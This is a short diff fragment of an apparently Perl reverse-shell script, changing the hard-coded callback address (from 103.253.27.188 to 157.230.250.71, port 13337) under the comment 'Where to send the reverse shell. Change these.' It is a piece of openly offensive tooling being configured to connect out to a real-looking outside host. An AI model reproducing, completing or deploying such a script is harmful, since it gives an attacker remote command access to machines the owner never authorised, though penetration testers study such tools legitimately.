@@ -42,7 +42,7 @@ use POSIX;
 my $VERSION = "1.0";
 
 # Where to send the reverse shell.  Change these.
-my $ip = '103.253.27.188';
+my $ip = '157.230.250.71';
 my $port = 13337;
 
 # Options
